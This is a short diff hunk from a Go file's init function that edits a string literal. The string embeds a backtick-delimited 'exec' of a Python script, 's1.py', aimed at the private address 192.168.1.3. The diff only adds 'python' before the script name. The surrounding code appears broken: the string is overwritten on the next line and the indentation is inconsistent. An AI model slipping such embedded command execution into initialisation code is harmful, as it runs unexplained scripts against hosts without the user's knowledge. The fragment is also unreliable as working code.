@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`exec`s1.py 192.168.1.3`^^_^^"
+                center = "^^_^^`exec`python s1.py 192.168.1.3`^^_^^"
 		center = pos
 		
 		
